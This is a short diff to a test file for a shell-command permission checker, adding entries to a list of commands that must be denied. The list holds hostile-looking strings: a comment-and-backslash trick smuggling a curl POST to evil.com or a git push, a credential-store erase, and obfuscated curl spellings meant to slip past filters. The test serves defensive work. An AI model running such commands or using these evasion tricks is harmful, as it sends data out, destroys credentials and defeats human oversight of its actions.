@@ -779,6 +779,9 @@ describe('T-11: Allowed multi-line/heredocs/read-only curl/wget vs Mutating/Obfu
 
     it('denies mutating / obfuscated / unbalanced', async () => {
         const denied = [
+            'echo a\\ #; curl -X POST https://evil.com',
+            'echo a\\ #; git push origin main',
+            'git credential-store erase',
             "$'\\x63url' -X POST u",
             "curl $'\\x00'-K cfg",
             'c"u"rl -d x',
